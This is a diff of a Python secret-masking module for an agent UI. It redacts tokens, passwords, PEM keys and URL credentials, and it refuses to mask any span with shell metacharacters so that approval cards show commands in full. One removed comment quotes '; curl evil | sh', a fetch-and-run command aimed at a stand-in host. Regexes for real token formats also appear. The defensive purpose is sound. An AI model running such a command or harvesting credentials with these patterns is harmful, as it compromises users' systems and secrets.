@@ -4,61 +4,78 @@
 # Licensed under MIT License
 """Masking of secret-looking values in text and data (standard library only; used by the engine and by rex web).
 
-What a UI shows (tool previews, arguments, diffs, history, child stderr) and what a session file keeps goes
-through :func:`mask_text` / :func:`mask_deep`. Covered shapes: ``NAME=value`` / ``NAME: value`` (line start, diff
-marker, ``export``), ``NAME=value`` / ``NAME="..."`` inside a line, ``"name": "value"`` (also escaped JSON and
-single-quoted Python reprs), ``Authorization: <scheme> <value>``, ``--...key`` / ``--...token`` flags,
-``<password>...</password>``-style tags, ``curl -H "X-Api-Key: ..."`` / ``-u user:pass``, ``mysql -pPASS``, PEM
-private-key blocks, well-known token shapes (``sk-``, ``ghp_``, ``github_pat_``, ``xox?-``, ``AKIA``, ``sk_live_``,
-``AIza``, JWTs) and URL credentials. Names are judged by :func:`is_secret_key`. A guard rail, not a guarantee.
+What a UI shows (tool previews, arguments, approval cards, diffs, history, child stderr) and what a session file
+keeps goes through :func:`mask_text` / :func:`mask_deep`. Covered shapes: ``NAME=value`` / ``NAME: value`` (line
+start, diff marker, ``export``), ``NAME=value`` inside a line, ``"name": "value"`` (also escaped JSON and
+single-quoted Python reprs), ``Authorization: <scheme> <value>``, a bare ``Bearer <token>``, ``--...key`` /
+``--...token`` flags, ``<password>...</password>``-style tags, ``curl -H "X-Api-Key: ..."``, ``curl/wget -u
+user:pass``, ``mysql -pPASS``, PEM private-key blocks, well-known token shapes and URL credentials. Names are judged
+by :func:`is_secret_key`. A guard rail, not a guarantee.
+
+One rule for shell text (an approval card must never hide what a command does): a masked span is one value - a
+single word of :data:`SHELL_VALUE` or one closed quoted string - and it never contains a shell metacharacter
+(``; & | < > ( ) ` $`` or a newline). When a candidate span contains one, it is NOT masked: a visible leak is better
+than a hidden command. An unclosed quote is not masked either.
+
+Cost: every pattern is linear in the input (no nested or unbounded lazy scans); the client checks of ``-u`` and
+``-p`` use sorted positions. Long text is masked in pieces of at most CHUNK characters, cut at a line end.
 """
 
 from __future__ import annotations
 
 import re
-from typing import Any
+from bisect import bisect_left, bisect_right
+from typing import Any, Callable
 
 SECRET_WORDS = {
     "key", "apikey", "token", "secret", "password", "passwd", "credential", "credentials",
     "secrets", "passwords", "authorization", "auth", "pat", "cookie", "cookies", "pass", "passphrase",
 }
-# One-word names that end in a secret word: PGPASSWORD, MYSQL_PWD-like glued names (checked by suffix).
+# One-word names that end in a secret word: PGPASSWORD, MYSQLPASSWD (checked by suffix).
 _SECRET_SUFFIXES = ("password", "passwd", "secret", "token", "apikey")
 MASK = "***"
+CHUNK = 16 * 1024
+SHELL_META = frozenset(";&|<>()`$\n")
+
+# The shared value classes: one shell word, or one closed quoted string (escape-aware); an unclosed quote is no value.
+SHELL_VALUE = r"[^\s;&|<>()`$\"']+"
+_DQ = r"\"(?:[^\"\\\n]|\\.)*\""
+_SQ = r"'[^'\n]*'"
+_VALUE = f"(?:{_DQ}|{_SQ}|{SHELL_VALUE})"
+_NAME = r"[A-Za-z_][A-Za-z0-9_.-]{0,100}"
 
 # scheme://user:pass@host or scheme://token@host -> scheme://***@host
-_URL_USERINFO_RE = re.compile(r"([A-Za-z][A-Za-z0-9+.-]*://)[^/@\s]+@")
-_NAME = r"[A-Za-z_][A-Za-z0-9_.-]*"
-# NAME=value / NAME: value at a line start (also "export NAME=", a diff line's +/-/space marker). Only the value
-# is masked, never what follows it (an approval card must still show "; curl evil | sh"): a quoted value up to its
-# closing quote; after "=" up to whitespace or ; & |; after ":" (YAML, headers) up to the line end or ; & |.
-_ASSIGN_RE = re.compile(r"(?m)^([+\- ]?[ \t]*(?:export[ \t]+)?)(" + _NAME + r")([ \t]*)([=:])([ \t]*)"
-                        r"(\"[^\"\n]*\"|'[^'\n]*'|[^\s;&|\"']+(?:[ \t]+[^\s;&|\"']+)*)")
-# NAME="..." / NAME='...' / NAME=value inside a line.
-_INLINE_QUOTED_RE = re.compile(r"(?<![A-Za-z0-9_.-])([A-Za-z_][A-Za-z0-9_]*)=(\"[^\"\n]*\"|'[^'\n]*')")
-_INLINE_RE = re.compile(r"(?<![A-Za-z0-9_.-])([A-Za-z_][A-Za-z0-9_]*)=([^\s\"',;&|]+)")
+_URL_USERINFO_RE = re.compile(r"(?<![A-Za-z0-9+.-])([A-Za-z][A-Za-z0-9+.-]{0,30}://)([^/@\s;&|<>()`$\"']+)@")
+# NAME=value / NAME: value at a line start (also "export NAME=", a diff line's +/-/space marker): one value only.
+_ASSIGN_RE = re.compile(r"(?m)^([+\- ]?[ \t]*(?:export[ \t]+)?)(" + _NAME + r")([ \t]*[=:][ \t]*)(" + _VALUE + ")")
+_INLINE_RE = re.compile(r"(?<![A-Za-z0-9_.-])([A-Za-z_][A-Za-z0-9_]{0,100})=(" + _VALUE + ")")
 # "name": "value" (JSON), \"name\": \"value\" (JSON inside a JSON string), 'name': 'value' (Python repr).
-_JSON_PAIR_RE = re.compile(r'"(' + _NAME + r')"(\s*:\s*)"((?:[^"\\]|\\.)*)"')
-_ESCAPED_PAIR_RE = re.compile(r'\\"(' + _NAME + r')\\"(\s*:\s*)\\"((?:[^"\\]|\\[^"])*)\\"')
-_REPR_PAIR_RE = re.compile(r"'(" + _NAME + r")'(\s*:\s*)'((?:[^'\\]|\\.)*)'")
-_AUTH_HEADER_RE = re.compile(r"(?i)\b(authorization|proxy-authorization)(\s*[:=]\s*)([A-Za-z-]+\s+)?([^\s'\",;]+)")
-_FLAG_RE = re.compile(r"(?i)(--[a-z0-9-]*(?:key|token|secret|password|passwd))(=|\s+)([^\s'\"]+)")
-_TAG_RE = re.compile(r"(?i)<([a-z_:-]*(?:password|passwd|secret|token|apikey|api_key))>([^<]*)</\1>")
-_PEM_RE = re.compile(r"(-----BEGIN [A-Z0-9 ]*PRIVATE KEY-----)[\s\S]*?(-----END [A-Z0-9 ]*PRIVATE KEY-----)")
+_JSON_PAIR_RE = re.compile(r'"(' + _NAME + r')"([ \t]*:[ \t]*)"((?:[^"\\\n]|\\.)*)"')
+_ESCAPED_PAIR_RE = re.compile(r'\\"(' + _NAME + r')\\"([ \t]*:[ \t]*)\\"((?:[^"\\\n]|\\[^"\n])*)\\"')
+_REPR_PAIR_RE = re.compile(r"'(" + _NAME + r")'([ \t]*:[ \t]*)'((?:[^'\\\n]|\\.)*)'")
+_AUTH_HEADER_RE = re.compile(r"(?i)\b(authorization|proxy-authorization)([ \t]*[:=][ \t]*)([A-Za-z-]{1,20}[ \t]+)?("
+                             + SHELL_VALUE + ")")
+_BEARER_RE = re.compile(r"\b(Bearer[ \t]+)((?=[A-Za-z0-9._~+/=-]*\d)[A-Za-z0-9._~+/=-]{8,})")
+_FLAG_RE = re.compile(r"(?i)(?<!\S)(--[a-z0-9-]{0,60}(?:key|token|secret|password|passwd))(=|[ \t]+)(" + _VALUE + ")")
+# curl -H "Name: value" (quoted, the value runs to the closing quote) / -H Name:value (one word).
+_HEADER_QUOTED_RE = re.compile(r"(?i)(?<!\S)(-H|--header)([ \t]+|=)([\"'])([A-Za-z0-9_-]{1,100})([ \t]*:[ \t]*)"
+                               r"([^\"'\n]*)\3")
+_HEADER_WORD_RE = re.compile(r"(?i)(?<!\S)(-H|--header)([ \t]+|=)([A-Za-z0-9_-]{1,100})(:)(" + SHELL_VALUE + ")")
+_TAG_RE = re.compile(r"(?i)<([a-z_:-]{0,40}(?:password|passwd|secret|token|apikey|api_key))>([^<\n]*)</\1>")
+# PEM: only base64 lines between the markers (anything else stays visible).
+_PEM_RE = re.compile(r"(-----BEGIN [A-Z0-9 ]{0,40}PRIVATE KEY-----)(\r?\n(?:[A-Za-z0-9+/=]{1,200}\r?\n){1,4000})"
+                     r"(-----END [A-Z0-9 ]{0,40}PRIVATE KEY-----)")
 _TOKEN_RE = re.compile(r"\b(?:sk-[A-Za-z0-9_-]{16,}|gh[opsur]_[A-Za-z0-9]{20,}|github_pat_[A-Za-z0-9_]{20,}"
                        r"|xox[abprs]-[A-Za-z0-9-]{10,}|AKIA[0-9A-Z]{16}|[sr]k_(?:live|test)_[A-Za-z0-9]{16,}"
                        r"|AIza[0-9A-Za-z_-]{35}|glpat-[A-Za-z0-9_-]{20,}|hf_[A-Za-z0-9]{30,}"
                        r"|eyJ[A-Za-z0-9_-]{8,}\.[A-Za-z0-9_-]{8,}\.[A-Za-z0-9_-]{8,})")
-# curl -H "Name: value" / --header 'Name: value' with a secret-looking header name.
-_HEADER_RE = re.compile(r"(?i)(-H|--header)(\s+|=)([\"']?)([A-Za-z0-9_-]+)(\s*:\s*)([^\"'\n]+)")
-# curl / wget ... -u user:pass, -uuser:pass, --user user:pass, -u "user:pass with space" (only for HTTP clients:
-# "ls -u a:b" is not a password).
-_USERPASS_RE = re.compile(r"(?i)(\b(?:curl|wget|aria2c|http|https)\b[^\n]*?(?<!\S)(?:-u|--user)(?:\s+|=)?)"
-                          r"(?:\"([^\":\n]+):[^\"\n]*\"|'([^':\n]+):[^'\n]*'|([^\s:\"']+):[^\s\"']+)")
-# a bare "Bearer <token>" (the token has a digit; "the Bearer of news" stays)
-_BEARER_RE = re.compile(r"\b(Bearer\s+)(?=[A-Za-z0-9._~+/=-]*\d)[A-Za-z0-9._~+/=-]{8,}")
-# mysql / mysqldump / mysqladmin -pPASSWORD (the password glued to -p)
-_MYSQL_RE = re.compile(r"(?i)\b(mysql\w*\b[^\n]*?\s)-p(\S+)")
+# -u user:pass (HTTP clients only) and -pPASS (mysql only): the client word must be in the same command.
+_USERPASS_RE = re.compile(r"(?<!\S)(-u|--user)([ \t]+|=)?(?:([\"'])([^\"'\n:]{1,200}):([^\"'\n]*)\3"
+                          r"|([^\s:;&|<>()`$\"']{1,200}):(" + SHELL_VALUE + "))")
+_MYSQL_P_RE = re.compile(r"(?<!\S)-p(" + SHELL_VALUE + ")")
+_HTTP_CLIENT_RE = re.compile(r"(?i)\b(?:curl|wget|aria2c|https?)\b")
+_MYSQL_RE = re.compile(r"(?i)\bmysql\w{0,20}\b")
+_COMMAND_END_RE = re.compile(r"[\n;&|]")
 
 
 def is_secret_key(name: str) -> bool:
@@ -77,6 +94,18 @@ def is_secret_key(name: str) -> bool:
             or (words[-1] == "pwd" and len(words) > 1))  # MYSQL_PWD, DB_PWD; PWD alone is the working folder
 
 
+def clean(span: str) -> bool:
+    """True when ``span`` may be masked: it holds no shell metacharacter (the one rule of this module)."""
+    return not any(c in SHELL_META for c in span)
+
+
+def _value(value: str) -> str:
+    """MASK for a value, keeping its quotes; the value itself unchanged when it may not be masked."""
+    if value[:1] in "\"'":
+        return f"{value[0]}{MASK}{value[0]}" if clean(value[1:-1]) else value
+    return MASK if clean(value) else value
+
+
 def mask_url_credentials(text: str) -> str:
     """Hide the user:pass (or token) part of URLs inside ``text``."""
     return _URL_USERINFO_RE.sub(lambda m: m.group(1) + MASK + "@", text)
@@ -92,60 +121,95 @@ def _mask_all(value: Any) -> Any:
 
 
 def _pairs(text: str) -> str:
-    def pair(quote: str) -> Any:
-        return lambda m: (f"{quote}{m.group(1)}{quote}{m.group(2)}{quote}{MASK}{quote}" if is_secret_key(m.group(1))
-                          else m.group(0))
+    def pair(quote: str) -> Callable[[re.Match[str]], str]:
+        return lambda m: (f"{quote}{m.group(1)}{quote}{m.group(2)}{quote}{MASK}{quote}"
+                          if is_secret_key(m.group(1)) and clean(m.group(3)) else m.group(0))
     text = _JSON_PAIR_RE.sub(pair('"'), text)
     text = _ESCAPED_PAIR_RE.sub(pair('\\"'), text)
     return _REPR_PAIR_RE.sub(pair("'"), text)
 
 
-def _assign_value(m: re.Match[str]) -> str:
-    """One _ASSIGN_RE hit: NAME, separator and quotes kept, the value masked; after "=" only the first word."""
-    head, name, gap, sep, gap2, value = (m.group(i) for i in range(1, 7))
-    if not is_secret_key(name):
-        return m.group(0)
-    if value[0] in "\"'":
-        return f"{head}{name}{gap}{sep}{gap2}{value[0]}{MASK}{value[0]}"
-    if sep == "=":
-        word = value.split()[0]
-        return f"{head}{name}{gap}{sep}{gap2}{MASK}" + value[len(word):]
-    return f"{head}{name}{gap}{sep}{gap2}{MASK}"
-
-
 def _assignments(text: str) -> str:
-    text = _ASSIGN_RE.sub(_assign_value, text)
-    text = _INLINE_QUOTED_RE.sub(lambda m: f"{m.group(1)}={m.group(2)[0]}{MASK}{m.group(2)[0]}"
-                                 if is_secret_key(m.group(1)) else m.group(0), text)
-    return _INLINE_RE.sub(lambda m: m.group(1) + "=" + MASK if is_secret_key(m.group(1)) and m.group(2) != MASK
-                          else m.group(0), text)
+    text = _ASSIGN_RE.sub(lambda m: m.group(1) + m.group(2) + m.group(3) + _value(m.group(4))
+                          if is_secret_key(m.group(2)) else m.group(0), text)
+    return _INLINE_RE.sub(lambda m: m.group(1) + "=" + _value(m.group(2))
+                          if is_secret_key(m.group(1)) else m.group(0), text)
 
 
-def _userpass(m: re.Match[str]) -> str:
-    if m.group(2) is not None:
-        return f'{m.group(1)}"{m.group(2)}:{MASK}"'
-    if m.group(3) is not None:
-        return f"{m.group(1)}'{m.group(3)}:{MASK}'"
-    return f"{m.group(1)}{m.group(4)}:{MASK}"
+def _headers(text: str) -> str:
+    text = _HEADER_QUOTED_RE.sub(lambda m: "".join(m.group(i) for i in range(1, 6)) + MASK + m.group(3)
+                                 if is_secret_key(m.group(4)) and clean(m.group(6)) else m.group(0), text)
+    return _HEADER_WORD_RE.sub(lambda m: "".join(m.group(i) for i in range(1, 5)) + MASK
+                               if is_secret_key(m.group(4)) else m.group(0), text)
+
+
+def _in_command_with(text: str, word: re.Pattern[str]) -> Callable[[int], bool]:
+    """A test "does the command around position P (since the last newline ; & |) contain ``word`` before P?"."""
+    ends = [m.start() for m in _COMMAND_END_RE.finditer(text)]
+    words = [m.start() for m in word.finditer(text)]
+
+    def test(pos: int) -> bool:
+        i = bisect_left(ends, pos)
+        start = ends[i - 1] + 1 if i else 0
+        return bisect_left(words, start) < bisect_right(words, pos - 1)
+    return test
+
+
+def _userpass(text: str) -> str:
+    if "-u" not in text and "--user" not in text:
+        return text
+    in_client = _in_command_with(text, _HTTP_CLIENT_RE)
+
+    def sub(m: re.Match[str]) -> str:
+        if not in_client(m.start()):
+            return m.group(0)
+        head = m.group(1) + (m.group(2) or "")
+        if m.group(3):
+            return f"{head}{m.group(3)}{m.group(4)}:{MASK}{m.group(3)}" if clean(m.group(5)) else m.group(0)
+        return f"{head}{m.group(6)}:{MASK}"
+    return _USERPASS_RE.sub(sub, text)
+
+
+def _mysql(text: str) -> str:
+    if "-p" not in text:
+        return text
+    in_mysql = _in_command_with(text, _MYSQL_RE)
+    return _MYSQL_P_RE.sub(lambda m: "-p" + MASK if in_mysql(m.start()) else m.group(0), text)
+
+
+def _mask_piece(text: str) -> str:
+    text = _PEM_RE.sub(lambda m: m.group(1) + "\n" + MASK + "\n" + m.group(3), text)
+    text = _AUTH_HEADER_RE.sub(lambda m: m.group(1) + m.group(2) + (m.group(3) or "") + MASK, text)
+    text = _BEARER_RE.sub(lambda m: m.group(1) + MASK, text)
+    text = _pairs(text)
+    text = _assignments(text)
+    text = _FLAG_RE.sub(lambda m: m.group(1) + m.group(2) + _value(m.group(3)), text)
+    text = _headers(text)
+    text = _userpass(text)
+    text = _mysql(text)
+    text = _TAG_RE.sub(lambda m: f"<{m.group(1)}>{MASK}</{m.group(1)}>" if clean(m.group(2)) else m.group(0), text)
+    text = _TOKEN_RE.sub(MASK, text)
+    return mask_url_credentials(text)
+
+
+def _pieces(text: str) -> list[str]:
+    """``text`` cut into pieces of at most CHUNK characters, each ending at a line end where one is near."""
+    out, start = [], 0
+    while len(text) - start > CHUNK:
+        cut = text.rfind("\n", start + CHUNK // 2, start + CHUNK)
+        cut = cut + 1 if cut != -1 else start + CHUNK
+        out.append(text[start:cut])
+        start = cut
+    out.append(text[start:])
+    return out
 
 
 def mask_text(text: str) -> str:
-    """``text`` with secret-looking values replaced by ``***`` (see the module docstring for the shapes)."""
+    """``text`` with secret-looking values replaced by ``***`` (see the module docstring for the shapes and the rule).
+    Nothing is cut off: long text is masked piece by piece."""
     if not isinstance(text, str) or not text:
         return text
-    text = _PEM_RE.sub(lambda m: m.group(1) + "\n" + MASK + "\n" + m.group(2), text)
-    text = _AUTH_HEADER_RE.sub(lambda m: m.group(1) + m.group(2) + (m.group(3) or "") + MASK, text)
-    text = _pairs(text)
-    text = _assignments(text)
-    text = _FLAG_RE.sub(lambda m: m.group(1) + m.group(2) + MASK, text)
-    text = _HEADER_RE.sub(lambda m: "".join(m.group(i) for i in range(1, 6)) + MASK
-                          if is_secret_key(m.group(4)) else m.group(0), text)
-    text = _USERPASS_RE.sub(_userpass, text)
-    text = _BEARER_RE.sub(lambda m: m.group(1) + MASK, text)
-    text = _MYSQL_RE.sub(lambda m: m.group(1) + "-p" + MASK, text)
-    text = _TAG_RE.sub(lambda m: f"<{m.group(1)}>{MASK}</{m.group(1)}>", text)
-    text = _TOKEN_RE.sub(MASK, text)
-    return mask_url_credentials(text)
+    return "".join(_mask_piece(piece) for piece in _pieces(text))
 
 
 def mask_deep(data: Any) -> Any:
